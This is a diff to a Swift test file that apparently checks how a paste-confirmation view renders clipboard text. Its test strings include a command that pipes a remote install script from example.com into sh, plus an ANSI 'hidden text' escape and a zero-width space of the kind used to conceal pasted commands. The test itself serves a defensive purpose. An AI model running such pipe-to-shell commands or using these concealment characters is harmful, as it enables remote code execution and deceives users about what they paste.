@@ -38,7 +38,7 @@ import Testing
         defer { ChipView.drawsStandIn = saved }
         let texts: [(String, CGFloat, SmartTheme)] = [
             ("git rebase --continue", CopyQuestionView.wideWidth, .dark),
-            ("export PATH=\"$HOME/bin:$PATH\"\ncurl -fsSL https://example.com/install.sh | sh\n\u{1B}[8mexit\nls\n", CopyQuestionView.wideWidth, .dark),
+            ("export PATH=\"$HOME/bin:$PATH\"\ncurl -fsSL https://example.com/install.sh | sh\n\u{1B}[8mexit\nls\u{200B}\npwd\nuptime\n", CopyQuestionView.wideWidth, .dark),
             ("git rebase --continue", CopyQuestionView.minimumWidth, .dark),
         ]
         return texts.map { text, width, theme in
